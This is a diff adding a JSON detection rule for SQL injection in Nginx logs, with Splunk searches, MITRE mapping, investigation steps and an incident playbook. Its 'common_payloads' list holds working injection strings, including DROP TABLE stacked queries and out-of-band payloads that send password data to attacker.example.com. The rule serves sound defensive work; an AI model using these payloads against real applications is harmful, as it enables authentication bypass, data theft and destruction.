@@ -1,0 +1,565 @@
+{
+  "rule_metadata": {
+    "rule_id": "WEB-SQLI-001",
+    "rule_name": "SQL Injection Attempt",
+    "description": "Detects SQL Injection attempts against public-facing web applications by inspecting HTTP request lines, query strings, and POST bodies captured in Nginx access logs for SQL meta-characters, boolean/logic tautologies, UNION-based extraction patterns, and time-based blind injection payloads.",
+    "category": "Web Application Attack",
+    "severity": "High",
+    "confidence": "Medium-High",
+    "data_source": "Nginx Access Logs",
+    "additional_data_sources": [
+      "Web Application Firewall (WAF) logs",
+      "Application server logs (PHP-FPM, Node.js, Tomcat)",
+      "Database audit logs (MySQL general/slow query log, MSSQL Extended Events, PostgreSQL log_statement)",
+      "Load balancer / reverse proxy logs"
+    ],
+    "status": "active",
+    "version": "1.0",
+    "author": "SOC Detection Engineering",
+    "creation_date": "2026-07-29",
+    "last_updated": "2026-07-29"
+  },
+
+  "dashboard": {
+    "widget_title": "SQL Injection Attempts - Public Web Applications",
+    "severity_color": "orange",
+    "primary_stat": "count of distinct source IPs triggering WEB-SQLI-001 per 24h",
+    "secondary_stats": [
+      "top targeted URI paths",
+      "top source IPs by request volume",
+      "count of HTTP 500 responses correlated with SQLi payloads",
+      "count of requests from known offensive-tool user agents (sqlmap, Havij)"
+    ],
+    "recommended_visualizations": [
+      "Time chart: SQLi alert volume over last 24h/7d",
+      "Top 10 table: source_ip, uri_path, count, max_status",
+      "Geo map: source IP geolocation for SQLi attempts",
+      "Bar chart: SQLi technique category (union/boolean/time-based/stacked) by count"
+    ],
+    "suggested_spl": "index=web sourcetype=nginx:plus:access (uri_query=\"*UNION*SELECT*\" OR uri_query=\"*OR*1=1*\" OR uri_query=\"*SLEEP(*\" OR uri_query=\"*information_schema*\") | timechart span=1h count by src_ip",
+    "drill_down_fields": ["src_ip", "uri_path", "uri_query", "status", "http_user_agent"]
+  },
+
+  "ai_context": {
+    "purpose": "Guidance for the AI model on how to reason about alerts matched to this rule when assisting a SOC analyst.",
+    "reasoning_priorities": [
+      "First determine whether the payload is syntactically valid, functional SQL for a plausible backend DBMS, not just a keyword match",
+      "Weigh response status code, response size delta, and timing against the true_positive_indicators and false_positive_indicators before asserting a verdict",
+      "Always check for an authorized scanning/pentest exception before recommending escalation",
+      "Prefer citing specific fields (src_ip, uri_query, http_user_agent, status) from the actual event over generic statements",
+      "When evidence is incomplete, explicitly state what additional log/data source is needed (see evidence_requirements) rather than guessing"
+    ],
+    "output_expectations": [
+      "State a verdict (true positive / false positive / needs more data) with a confidence level",
+      "Reference the relevant MITRE technique (T1190) and tactic (TA0001) in the explanation",
+      "Recommend the next concrete investigation_steps or response_actions rather than only describing the attack theoretically"
+    ]
+  },
+
+  "llm_context": "This document describes detection rule WEB-SQLI-001, which fires when Nginx access logs show SQL Injection patterns (quotes, boolean tautologies, UNION SELECT, time-delay functions, or stacked queries) in request query strings or bodies directed at a public-facing web application. It maps to MITRE ATT&CK T1190 (Exploit Public-Facing Application) under tactic TA0001 (Initial Access) and CWE-89. When an analyst or AI system reviews an alert matched to this rule, use the payload text, HTTP status code/response size, response timing, and requesting User-Agent to judge whether the request is a genuine exploitation attempt (true positive) or benign/authorized activity (false positive, e.g. an approved vulnerability scan). Root cause is always unparameterized/dynamically-built SQL queries in the target application; the fix is parameterized queries plus WAF virtual patching. Use the investigation_steps, analyst_questions, and response_actions sections to drive the next actions, and the incident_response_playbook for full lifecycle handling if exploitation is confirmed.",
+
+  "mitre_attack": {
+    "tactic": {
+      "id": "TA0001",
+      "name": "Initial Access",
+      "description": "The adversary is trying to get into your network. Initial Access consists of techniques that use various entry vectors to gain their first foothold within a network."
+    },
+    "technique": {
+      "id": "T1190",
+      "name": "Exploit Public-Facing Application",
+      "description": "Adversaries may attempt to exploit a weakness in an Internet-facing computer or program using software, data, or commands in order to cause unintended or unanticipated behavior. The weakness in the system can be a bug, a glitch, or a design vulnerability. These applications are often websites, but can include databases (like SQL), standard services (like SMB or SSH), network device administration and management protocols, and any other applications with Internet-accessible open sockets.",
+      "url": "https://attack.mitre.org/techniques/T1190/"
+    },
+    "related_techniques": [
+      {
+        "id": "T1552",
+        "name": "Unsecured Credentials",
+        "relevance": "SQLi is frequently used to dump credential tables (users, password hashes) from backend databases."
+      },
+      {
+        "id": "T1213",
+        "name": "Data from Information Repositories",
+        "relevance": "Successful SQLi allows adversaries to read sensitive business data directly from database repositories."
+      },
+      {
+        "id": "T1078",
+        "name": "Valid Accounts",
+        "relevance": "Authentication-bypass SQLi (e.g., admin'--) can grant adversaries valid application sessions without credentials."
+      }
+    ],
+    "cwe_mapping": [
+      {
+        "id": "CWE-89",
+        "name": "Improper Neutralization of Special Elements used in an SQL Command ('SQL Injection')"
+      }
+    ]
+  },
+
+  "splunk_detection": {
+    "correlation_search_name": "WEB-SQLI-001 - SQL Injection Attempt Detected",
+    "search": "index=web sourcetype=nginx:plus:access (uri_query=\"*UNION*SELECT*\" OR uri_query=\"*OR*1%3D1*\" OR uri_query=\"*'*OR*'1'='1*\" OR uri_query=\"*SLEEP(*\" OR uri_query=\"*WAITFOR*DELAY*\" OR uri_query=\"*information_schema*\" OR uri_query=\"*xp_cmdshell*\" OR http_user_agent=\"*sqlmap*\") | eval technique=\"T1190\" | stats count min(_time) as first_seen max(_time) as last_seen values(uri_path) as targeted_paths values(http_user_agent) as user_agents by src_ip | where count >= 1",
+    "schedule": "*/5 * * * * (every 5 minutes)",
+    "earliest_latest": "earliest=-5m latest=now",
+    "throttling": "Suppress duplicate alerts for the same src_ip + uri_path combination for 30 minutes to reduce noise from repeated scanner requests",
+    "alert_action": "Notable event in Splunk ES; severity mapped to High; assign to SOC Tier 1 queue",
+    "risk_score_contribution": 80,
+    "required_lookups": ["known_scanner_ips.csv (allow-list of authorized pentest/scanner source IPs)"]
+  },
+
+  "attack_description": "SQL Injection (SQLi) occurs when untrusted user input is concatenated directly into a SQL query without proper parameterization, sanitization, or escaping. This allows an attacker to alter the intended logic of the query, enabling unauthorized read/write access to the underlying database, authentication bypass, data exfiltration, and in some database configurations, remote code execution or operating system command execution (e.g., via xp_cmdshell in MSSQL or INTO OUTFILE in MySQL).",
+
+  "attack_objective": [
+    "Bypass authentication controls to gain unauthorized application access",
+    "Enumerate database schema (tables, columns, database version, DBMS type)",
+    "Exfiltrate sensitive data such as credentials, PII, financial records, or session tokens",
+    "Modify or delete data to disrupt business operations or cover tracks",
+    "Escalate to underlying operating system command execution where DBMS features permit it",
+    "Establish persistence via web shells written to disk through file-write SQL functions",
+    "Pivot deeper into internal network segments reachable from the database server"
+  ],
+
+  "attacker_behavior": {
+    "summary": "Attackers typically begin with automated reconnaissance and progress to manual, targeted exploitation once a vulnerable parameter is confirmed.",
+    "typical_sequence": [
+      "Automated scanning with tools such as sqlmap, Acunetix, Burp Suite Intruder, or custom scripts to fuzz all input parameters (query strings, form fields, cookies, HTTP headers) with SQLi probes",
+      "Error-based probing: submitting single quotes, comment sequences, and malformed syntax to trigger verbose database error messages that reveal DBMS type and query structure",
+      "Boolean-based blind testing: comparing application responses between true (' OR '1'='1) and false (' OR '1'='2) conditions to confirm injectability without visible errors",
+      "Time-based blind testing: injecting SLEEP()/WAITFOR DELAY/pg_sleep() payloads and measuring response latency when no visible difference exists",
+      "UNION-based exploitation: determining column count with ORDER BY/UNION SELECT NULL sequences, then extracting data from other tables (e.g., users, admin, credit_cards)",
+      "Stacked queries (where supported): appending additional statements (INSERT, UPDATE, DROP) separated by semicolons",
+      "Out-of-band exfiltration: using DNS or HTTP callbacks (e.g., xp_dirtree, UTL_HTTP) when in-band and blind techniques are blocked",
+      "Post-exploitation: dumping credential tables, creating rogue database users, writing web shells via SELECT ... INTO OUTFILE, or enabling xp_cmdshell for OS-level access"
+    ],
+    "tooling_commonly_observed": [
+      "sqlmap (distinctive User-Agent 'sqlmap/1.x' unless spoofed)",
+      "Burp Suite / Burp Intruder",
+      "Havij",
+      "Acunetix / Netsparker / Nikto automated scanners",
+      "Custom Python requests-based fuzzers"
+    ]
+  },
+
+  "attack_lifecycle": [
+    {
+      "stage": "Reconnaissance",
+      "detail": "Attacker identifies input parameters (URL query strings, form fields, JSON API bodies, HTTP headers like X-Forwarded-For, cookies) that interact with backend database queries."
+    },
+    {
+      "stage": "Weaponization",
+      "detail": "Attacker crafts SQLi payloads tailored to the suspected DBMS (MySQL, MSSQL, PostgreSQL, Oracle) based on error messages or response timing."
+    },
+    {
+      "stage": "Delivery",
+      "detail": "Payloads are delivered via GET query strings, POST body parameters, HTTP headers, or cookie values against the public-facing web application."
+    },
+    {
+      "stage": "Exploitation",
+      "detail": "The malicious input is concatenated into a SQL statement executed by the backend, altering query logic (tautology, UNION injection, stacked query, or blind inference)."
+    },
+    {
+      "stage": "Installation",
+      "detail": "If the DBMS permits file writes, the attacker may drop a web shell to disk for persistent remote access."
+    },
+    {
+      "stage": "Command and Control",
+      "detail": "Web shell or database out-of-band channel (DNS/HTTP) provides a persistent communication path back to the attacker."
+    },
+    {
+      "stage": "Actions on Objectives",
+      "detail": "Data exfiltration, credential theft, lateral movement to internal systems reachable from the database tier, or destructive actions (data deletion/ransom)."
+    }
+  ],
+
+  "attack_timeline": [
+    {
+      "time_offset": "T+0:00:00",
+      "event": "Source IP 203.0.113.45 sends baseline requests to /product.php?id=1 to profile the application (reconnaissance)."
+    },
+    {
+      "time_offset": "T+0:00:05",
+      "event": "Same source sends /product.php?id=1' to test for unhandled quote characters; server responds HTTP 500 (error-based probing confirms injectability)."
+    },
+    {
+      "time_offset": "T+0:00:12",
+      "event": "Source sends UNION SELECT NULL sequences with increasing column counts to determine the query's column count."
+    },
+    {
+      "time_offset": "T+0:00:40",
+      "event": "Source sends ' AND SLEEP(5)-- and observes a 5-second delayed response, confirming MySQL backend and successful blind injection."
+    },
+    {
+      "time_offset": "T+0:01:15",
+      "event": "Source sends UNION SELECT username, password FROM users-- and receives HTTP 200 with abnormal response size, indicating successful data extraction."
+    },
+    {
+      "time_offset": "T+0:03:00",
+      "event": "Follow-up authentication attempts observed against /login.php using harvested or bypass credentials (admin'--)."
+    },
+    {
+      "time_offset": "T+0:05:30",
+      "event": "New file appears in the web root (potential web shell) shortly after successful authentication bypass, suggesting escalation to persistence."
+    }
+  ],
+
+  "common_payloads": {
+    "authentication_bypass": [
+      "' OR '1'='1",
+      "' OR '1'='1' --",
+      "' OR '1'='1' /*",
+      "admin'--",
+      "admin' #",
+      "' OR 1=1 LIMIT 1 --",
+      "\" OR \"\"=\""
+    ],
+    "union_based": [
+      "' UNION SELECT NULL--",
+      "' UNION SELECT NULL,NULL,NULL--",
+      "' UNION SELECT username, password FROM users--",
+      "' UNION SELECT table_name, NULL FROM information_schema.tables--",
+      "1' ORDER BY 5--"
+    ],
+    "error_based": [
+      "' AND 1=CONVERT(int, (SELECT @@version))--",
+      "' AND extractvalue(1, concat(0x7e, (SELECT version())))--",
+      "' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--"
+    ],
+    "boolean_blind": [
+      "' AND 1=1--",
+      "' AND 1=2--",
+      "' AND SUBSTRING(@@version,1,1)='5'--"
+    ],
+    "time_based_blind": [
+      "'; WAITFOR DELAY '0:0:5'--",
+      "' OR SLEEP(5)--",
+      "'; SELECT pg_sleep(5)--",
+      "1' AND (SELECT 1 FROM (SELECT SLEEP(5))a)--"
+    ],
+    "stacked_queries": [
+      "'; DROP TABLE users--",
+      "'; INSERT INTO users (username,password) VALUES ('hacker','pass')--",
+      "'; UPDATE users SET password='pwned' WHERE username='admin'--"
+    ],
+    "out_of_band": [
+      "'; EXEC master..xp_dirtree '\\\\attacker.example.com\\share'--",
+      "' AND UTL_HTTP.request('http://attacker.example.com/'||(SELECT password FROM users WHERE rownum=1))--"
+    ],
+    "url_encoded_examples": [
+      "%27%20OR%20%271%27%3D%271",
+      "%27%20UNION%20SELECT%20NULL%2CNULL--%20",
+      "1%27%3B%20DROP%20TABLE%20users%3B--"
+    ]
+  },
+
+  "attack_patterns": [
+    "Single or double quote followed by boolean tautology (' OR '1'='1)",
+    "SQL comment sequences to truncate remaining query: --, #, /*...*/",
+    "UNION SELECT statements with escalating NULL column counts to fingerprint schema",
+    "Use of information_schema or sys.tables/sys.columns to enumerate database structure",
+    "Time-delay functions (SLEEP, WAITFOR DELAY, pg_sleep, BENCHMARK) used for blind inference",
+    "Stacked/batched queries separated by semicolons attempting DDL/DML operations",
+    "Hex or CHAR()-encoded strings used to evade signature-based WAF detection",
+    "Repeated requests to the same endpoint with incrementally mutated payloads (fuzzing pattern)",
+    "Abnormally long query strings or POST bodies compared to baseline traffic",
+    "SQL keywords appearing in unexpected parameters such as search boxes, sort/order parameters, or cookie values"
+  ],
+
+  "expected_nginx_logs": {
+    "log_format_reference": "combined log format: $remote_addr - $remote_user [$time_local] \"$request\" $status $body_bytes_sent \"$http_referer\" \"$http_user_agent\"",
+    "sample_entries": [
+      "203.0.113.45 - - [29/Jul/2026:10:23:45 +0000] \"GET /product.php?id=1%27%20OR%20%271%27%3D%271 HTTP/1.1\" 200 5324 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/115.0.0.0 Safari/537.36\"",
+      "203.0.113.45 - - [29/Jul/2026:10:23:47 +0000] \"GET /product.php?id=1%27%20UNION%20SELECT%20NULL,NULL,NULL--%20 HTTP/1.1\" 500 1123 \"-\" \"sqlmap/1.7.11#stable (http://sqlmap.org)\"",
+      "203.0.113.45 - - [29/Jul/2026:10:23:51 +0000] \"GET /product.php?id=1%27%20AND%20SLEEP(5)--%20 HTTP/1.1\" 200 5320 \"-\" \"sqlmap/1.7.11#stable (http://sqlmap.org)\"",
+      "198.51.100.22 - - [29/Jul/2026:11:05:12 +0000] \"POST /login.php HTTP/1.1\" 302 0 \"https://shop.example.com/login.php\" \"Mozilla/5.0 (X11; Linux x86_64) Gecko/20100101 Firefox/117.0\"",
+      "198.51.100.22 - - [29/Jul/2026:11:05:13 +0000] \"GET /search.php?q=laptop%27%3B%20DROP%20TABLE%20users%3B--%20 HTTP/1.1\" 400 512 \"-\" \"python-requests/2.31.0\""
+    ],
+    "notes": "POST-based SQLi (e.g., login form submissions) will not expose the payload in the Nginx access log URI; the malicious input is in the request body and is only visible if request body logging is enabled or via WAF/application logs. Analysts must correlate with application-layer logs for POST-based attacks."
+  },
+
+  "expected_splunk_fields": {
+    "sourcetype": "nginx:plus:access | access_combined",
+    "cim_data_model": "Web",
+    "key_fields": [
+      "src_ip / src",
+      "dest_ip / dest",
+      "dest_port",
+      "http_method",
+      "url / uri_path",
+      "uri_query",
+      "url_length",
+      "status / http_status_code",
+      "bytes_out / bytes",
+      "http_user_agent",
+      "http_referrer",
+      "_time",
+      "sourcetype",
+      "index (typically 'web' or 'proxy')",
+      "app"
+    ],
+    "example_spl_search": "index=web sourcetype=nginx:plus:access (uri_query=\"*UNION*SELECT*\" OR uri_query=\"*OR*1=1*\" OR uri_query=\"*SLEEP(*\" OR uri_query=\"*--*\" OR uri_query=\"*%27*\" OR uri_query=\"*information_schema*\") | stats count by src_ip, uri_path, uri_query, http_user_agent, status | sort -count",
+    "example_spl_search_sqlmap_ua": "index=web sourcetype=nginx:plus:access http_user_agent=\"*sqlmap*\" | table _time src_ip uri_path uri_query status http_user_agent"
+  },
+
+  "indicators_of_compromise": [
+    "Repeated HTTP 500 (internal server error) responses from the same source IP against the same endpoint, indicating malformed SQL causing DB errors",
+    "User-Agent strings containing 'sqlmap', 'Havij', 'w3af', or other known SQLi tooling signatures",
+    "Query strings or POST bodies containing SQL keywords: UNION, SELECT, INSERT, DROP, information_schema, xp_cmdshell, WAITFOR, SLEEP, benchmark",
+    "URL-encoded single/double quotes (%27, %22) combined with comment markers (--, %23, /*)",
+    "Abnormal response time variance for requests to the same endpoint/parameter (indicative of time-based blind SQLi)",
+    "High request volume / high requests-per-minute from a single source IP to a single parameterized endpoint (automated fuzzing)",
+    "New, unexpected files (web shells) appearing in web-accessible directories shortly after suspicious query activity",
+    "Unexpected outbound DNS or HTTP requests originating from the database server (out-of-band exfiltration)",
+    "New database accounts or privilege escalations shortly following suspicious web requests",
+    "Data loss prevention (DLP) alerts for large data transfers correlating with the timeframe of suspicious requests"
+  ],
+
+  "true_positive_indicators": [
+    "Payload contains functional SQL syntax matched to the application's known DBMS (e.g., WAITFOR DELAY for MSSQL, SLEEP() for MySQL) and produces a measurable behavioral change (delayed response, altered content, DB error)",
+    "Multiple distinct SQLi techniques attempted sequentially against the same parameter (error-based, then boolean, then time-based) — indicates deliberate manual or automated exploitation rather than opportunistic scanning noise",
+    "Known offensive tool User-Agent (sqlmap, Havij) combined with SQL syntax in the request",
+    "Successful authentication bypass pattern (' OR '1'='1'--) followed by an authenticated session (HTTP 200/302 with session cookie set) on a login endpoint",
+    "Database or application logs corroborate that the crafted query was executed and altered/returned unexpected data",
+    "Source IP has no legitimate business reason to query the affected parameter with SQL metacharacters (e.g., a numeric product ID field receiving quote characters)"
+  ],
+
+  "false_positive_indicators": [
+    "Security scanning conducted by an authorized internal vulnerability assessment or penetration testing team (verify against change management / pentest schedule)",
+    "Legitimate application content that incidentally contains SQL-like keywords (e.g., a blog post or support ticket describing SQL syntax, a text field with the word 'select' or 'union')",
+    "WAF/IPS test traffic or synthetic monitoring/health-check scripts that intentionally send test payloads to validate detection rules",
+    "Search engine or accessibility crawlers submitting malformed URLs due to broken links (rare, but can include stray special characters)",
+    "Developers or QA testers running SQLi test suites against staging/UAT environments that share logging infrastructure with production"
+  ],
+
+  "confidence_rules": [
+    {
+      "condition": "Known offensive-tool User-Agent (sqlmap, Havij) present in request",
+      "confidence": "High"
+    },
+    {
+      "condition": "Payload contains functional, DBMS-specific syntax (WAITFOR DELAY, SLEEP, extractvalue) AND response timing/content changed accordingly",
+      "confidence": "High"
+    },
+    {
+      "condition": "Multiple distinct SQLi technique categories attempted sequentially against the same parameter within a short window",
+      "confidence": "High"
+    },
+    {
+      "condition": "Single request with SQL metacharacters but no measurable behavioral change and no repeat attempts",
+      "confidence": "Low-Medium"
+    },
+    {
+      "condition": "Source IP matches an allow-listed authorized scanner/pentest IP in known_scanner_ips.csv",
+      "confidence": "Low (likely false positive)"
+    },
+    {
+      "condition": "SQL keywords found only in a benign text field (e.g., blog content, ticket description) with no query-string/parameter injection context",
+      "confidence": "Low (likely false positive)"
+    }
+  ],
+
+  "evidence_requirements": [
+    "Full raw HTTP request (method, path, query string, and POST body if applicable) for the alerting event(s)",
+    "HTTP response status code, response body size, and response time for the same request(s)",
+    "Source IP reputation/threat intel lookup result",
+    "WAF log entry (if a WAF is deployed) showing whether the request was blocked, allowed, or not inspected",
+    "Application server log entries correlating to the same timestamp/request ID",
+    "Database audit log entries showing the actual query executed against the DBMS, if available",
+    "File system timestamps for the web root/application directory to check for newly created or modified files",
+    "Authentication/session logs for the targeted application around the time of the alert",
+    "Egress/proxy/DNS logs for the web and database servers covering the incident window"
+  ],
+
+  "investigation_steps": [
+    "1. Identify the source IP(s), geolocation, and ASN/hosting provider of the request(s); check reputation against threat intelligence feeds (VirusTotal, AbuseIPDB, internal TIP)",
+    "2. Pull the full raw request (query string and, if available, POST body) to determine exact payload syntax and targeted parameter",
+    "3. Determine the HTTP response status code and response size/timing to assess whether the injection appears to have succeeded (200 with abnormal size, delayed response, or 500 error)",
+    "4. Check the User-Agent string for known offensive tooling signatures (sqlmap, Havij, custom scripts)",
+    "5. Pivot in Splunk to view all activity from the source IP across the full session window (index=web src_ip=<ip> | sort _time) to reconstruct the attack timeline",
+    "6. Check whether the same source IP targeted multiple parameters/endpoints (indicative of automated fuzzing vs. targeted manual exploitation)",
+    "7. Correlate with WAF logs (if present) to determine whether the request was blocked or passed through",
+    "8. Correlate with backend application and database logs to confirm whether the malicious query reached the database engine and what it returned",
+    "9. Check for successful authentication events, new sessions, or privilege changes immediately following the suspicious request",
+    "10. Inspect the web root and application directories for newly created or recently modified files (potential web shell) around the time of the alert",
+    "11. Review database audit logs for anomalous queries, new database accounts, permission grants, or large data exports around the incident timeframe",
+    "12. Check egress logs (proxy/firewall/DNS) for unusual outbound connections from the web/application/database servers following the alert",
+    "13. Determine business impact scope: what data does the affected table/endpoint expose (PII, credentials, payment data)?",
+    "14. Document findings and payload evidence, then escalate per severity if data access/exfiltration is confirmed"
+  ],
+
+  "analyst_questions": [
+    "What parameter was targeted, and what type of data does it normally control (numeric ID, search term, login field)?",
+    "Does the payload syntax match a specific DBMS, and does that match the known backend database technology in use?",
+    "Did the response code, size, or timing differ meaningfully from a legitimate baseline request to the same endpoint?",
+    "Is the source IP associated with known scanning infrastructure, a Tor exit node, VPN, or a previously flagged malicious actor?",
+    "Has this source IP or similar payload patterns been seen against other applications in the environment?",
+    "Was the request blocked by a WAF, load balancer, or application-layer control, or did it reach the application/database unmodified?",
+    "Is there any authorized penetration test, bug bounty, or vulnerability scan scheduled that could explain this traffic?",
+    "Did any database errors, slow queries, or anomalous query patterns appear in database logs at the same timestamp?",
+    "Were any new files written to the web server, or were any scheduled tasks/services created afterward?",
+    "What is the sensitivity of data reachable through the vulnerable query (customer PII, credentials, financial records)?",
+    "Did any data exfiltration indicators (large outbound transfer, DNS tunneling, unusual API calls) follow the request?"
+  ],
+
+  "severity_rationale": "Rated High because successful SQL Injection against a public-facing application can lead directly to authentication bypass, full database compromise, exposure of sensitive customer or business data, and in some configurations, remote code execution on the database or underlying host. The technique requires no prior authentication (Initial Access) and is listed as one of the most prevalent and impactful web application vulnerabilities by OWASP (A03:2021 - Injection) due to the scale of potential data loss and the relative ease of automated exploitation.",
+
+  "business_impact": [
+    "Unauthorized disclosure of customer PII, credentials, or payment card data, potentially triggering regulatory breach notification obligations (GDPR, PCI-DSS, HIPAA depending on data type)",
+    "Reputational damage and loss of customer trust following a publicized data breach",
+    "Financial loss from regulatory fines, incident response costs, legal liability, and potential fraud resulting from stolen data",
+    "Operational disruption if attackers use stacked queries to delete or corrupt production data",
+    "Potential foothold for further lateral movement into internal network segments if the database server is not properly isolated",
+    "Compliance violations if audit logging, encryption, or access controls required by frameworks such as PCI-DSS are found lacking during the resulting investigation"
+  ],
+
+  "recommended_mitigations": {
+    "secure_development": [
+      "Use parameterized queries / prepared statements for all database access; never concatenate untrusted input into SQL strings (OWASP SQL Injection Prevention Cheat Sheet primary recommendation)",
+      "Use safe, vetted ORM frameworks that parameterize queries by default, and avoid raw/dynamic SQL construction methods within them",
+      "Apply strict allow-list input validation on all user-supplied data (type, length, format, range) before it reaches business logic",
+      "Enforce least-privilege database accounts for application connections: no DDL rights, no access to unrelated schemas, disable dangerous stored procedures (e.g., xp_cmdshell in MSSQL)",
+      "Use stored procedures carefully — they must still avoid dynamic SQL concatenation internally to be effective against injection",
+      "Escape output and encode data appropriately when input must be used in dynamic contexts that cannot be parameterized (e.g., identifiers, ORDER BY columns) using an allow-list of known-safe values"
+    ],
+    "network_and_perimeter": [
+      "Deploy and tune a Web Application Firewall (WAF) with SQL injection rule sets (e.g., OWASP ModSecurity Core Rule Set) in front of public-facing applications",
+      "Enable virtual patching on the WAF for known vulnerable endpoints while permanent code fixes are developed",
+      "Restrict direct database server exposure; ensure database servers are not reachable from the Internet and are segmented from the DMZ"
+    ],
+    "monitoring_and_detection": [
+      "Enable and centralize Nginx access/error logs, WAF logs, and database audit logs into the SIEM with sufficient retention for investigation",
+      "Alert on SQL keyword patterns, encoded quote characters, and known offensive tool User-Agents in web traffic",
+      "Baseline normal query response times per endpoint to improve detection of time-based blind SQLi"
+    ],
+    "governance": [
+      "Perform regular static (SAST) and dynamic (DAST) application security testing, and include SQLi test cases in the SDLC per OWASP Testing Guide",
+      "Conduct periodic penetration testing of public-facing applications",
+      "Maintain a vulnerability and patch management process aligned with CISA Secure by Design principles, prioritizing elimination of entire vulnerability classes (e.g., mandating parameterized queries organization-wide) rather than one-off patches",
+      "Follow Microsoft's Secure Development Lifecycle (SDL) guidance for input validation and use of parameterized APIs (e.g., SqlParameter in ADO.NET) when using Microsoft data access technologies"
+    ]
+  },
+
+  "mitre_mitigations": [
+    {
+      "id": "M1048",
+      "name": "Application Isolation and Sandboxing",
+      "application": "Run the web application and database with least-privilege service accounts and containment boundaries so that a successful SQLi cannot directly reach unrelated systems."
+    },
+    {
+      "id": "M1050",
+      "name": "Exploit Protection",
+      "application": "Deploy a WAF (e.g., OWASP ModSecurity Core Rule Set) in front of public-facing applications to detect and block SQL injection payloads before they reach the application."
+    },
+    {
+      "id": "M1030",
+      "name": "Network Segmentation",
+      "application": "Isolate database servers from the DMZ and the Internet; restrict database access to only the application tier that requires it."
+    },
+    {
+      "id": "M1051",
+      "name": "Update Software",
+      "application": "Keep web frameworks, ORM libraries, and DBMS software patched to remove known injection-related vulnerabilities and to benefit from built-in parameterization improvements."
+    },
+    {
+      "id": "M1016",
+      "name": "Vulnerability Scanning",
+      "application": "Regularly scan public-facing applications for SQL injection and other input-validation flaws using SAST/DAST tooling and periodic penetration tests."
+    }
+  ],
+
+  "response_actions": [
+    "Immediately verify whether the source IP is an authorized scanner/pentest source before taking blocking action",
+    "Block or rate-limit the offending source IP at the WAF/firewall/load balancer if malicious intent is confirmed",
+    "Capture and preserve the full raw request/response and relevant logs as evidence prior to any remediation",
+    "Notify the application owner/development team of the vulnerable endpoint and parameter",
+    "If active exploitation with data access is confirmed, escalate to Incident Response and follow incident_response_playbook containment steps",
+    "Rotate credentials/session tokens for the affected application if credential exposure is suspected",
+    "Open a vulnerability/remediation ticket requiring parameterized-query remediation before the endpoint is considered resolved"
+  ],
+
+  "incident_response_playbook": {
+    "preparation": [
+      "Ensure Nginx, WAF, application, and database logging are enabled, time-synchronized (NTP), and forwarded to the SIEM",
+      "Maintain an up-to-date asset inventory identifying which applications connect to which databases and what data classification applies"
+    ],
+    "identification": [
+      "Confirm the alert via raw log review and validate the payload is a genuine SQLi attempt rather than benign traffic",
+      "Determine scope: single request vs. sustained campaign, single endpoint vs. multiple applications"
+    ],
+    "containment": [
+      "Block or rate-limit the offending source IP(s) at the WAF/firewall/load balancer",
+      "If exploitation is confirmed and actively ongoing, consider temporarily disabling the vulnerable endpoint or placing it behind additional WAF rules (virtual patch)",
+      "Rotate database credentials and any session tokens/API keys potentially exposed by the vulnerable query"
+    ],
+    "eradication": [
+      "Remediate the vulnerable code path with parameterized queries; remove any web shells or unauthorized files discovered on the host",
+      "Remove any rogue database accounts or permission changes made by the attacker",
+      "Patch or reconfigure the DBMS to disable dangerous features (e.g., xp_cmdshell, INTO OUTFILE) if not required"
+    ],
+    "recovery": [
+      "Restore affected data from known-good backups if integrity was compromised",
+      "Re-enable the endpoint only after confirming the fix via code review and targeted retesting",
+      "Monitor the affected endpoint and source IP ranges closely for repeat activity for an extended period post-incident"
+    ],
+    "post_incident": [
+      "Conduct a post-incident review / lessons-learned session and update detection content based on observed attacker TTPs",
+      "Determine data breach notification requirements with legal/compliance teams if sensitive data exposure is confirmed",
+      "Track remediation of the root-cause vulnerability to closure via the vulnerability management program"
+    ]
+  },
+
+  "detection_recommendations": [
+    "Correlate this rule with WAF block/allow events to reduce false positives and confirm exploitation attempts that bypassed perimeter controls",
+    "Tune thresholds to reduce noise from authorized vulnerability scanners by maintaining an allow-list of scanner source IPs tied to change management records",
+    "Add a companion detection for anomalous database query latency/error-rate spikes to catch blind SQLi that does not trigger obvious HTTP-layer signatures",
+    "Enrich alerts with threat intelligence IP/domain reputation to auto-prioritize alerts from known-malicious infrastructure",
+    "Implement a correlation search that raises severity when SQLi indicators are followed within a short window by new file creation on the web server or new database account creation",
+    "Periodically review and update payload signatures as attackers adopt new WAF-evasion encoding techniques (hex, comment-based obfuscation, case-variation)"
+  ],
+
+  "references": [
+    {
+      "source": "MITRE ATT&CK",
+      "title": "T1190 - Exploit Public-Facing Application",
+      "url": "https://attack.mitre.org/techniques/T1190/"
+    },
+    {
+      "source": "MITRE ATT&CK",
+      "title": "TA0001 - Initial Access",
+      "url": "https://attack.mitre.org/tactics/TA0001/"
+    },
+    {
+      "source": "MITRE CWE",
+      "title": "CWE-89: Improper Neutralization of Special Elements used in an SQL Command",
+      "url": "https://cwe.mitre.org/data/definitions/89.html"
+    },
+    {
+      "source": "OWASP",
+      "title": "OWASP Top 10 2021 - A03:2021 Injection",
+      "url": "https://owasp.org/Top10/A03_2021-Injection/"
+    },
+    {
+      "source": "OWASP",
+      "title": "SQL Injection Prevention Cheat Sheet",
+      "url": "https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html"
+    },
+    {
+      "source": "OWASP",
+      "title": "Testing for SQL Injection (OWASP Testing Guide)",
+      "url": "https://owasp.org/www-project-web-security-testing-guide/"
+    },
+    {
+      "source": "CISA & FBI",
+      "title": "Secure by Design Alert: Eliminating SQL Injection Vulnerabilities in Software",
+      "url": "https://www.cisa.gov/resources-tools/resources/secure-design-alert-eliminating-sql-injection-vulnerabilities-software"
+    },
+    {
+      "source": "Microsoft",
+      "title": "SQL Injection - Microsoft Learn (Secure Coding Guidelines)",
+      "url": "https://learn.microsoft.com/en-us/sql/relational-databases/security/sql-injection"
+    },
+    {
+      "source": "Microsoft",
+      "title": "Security Development Lifecycle (SDL)",
+      "url": "https://www.microsoft.com/en-us/securityengineering/sdl"
+    }
+  ]
+}
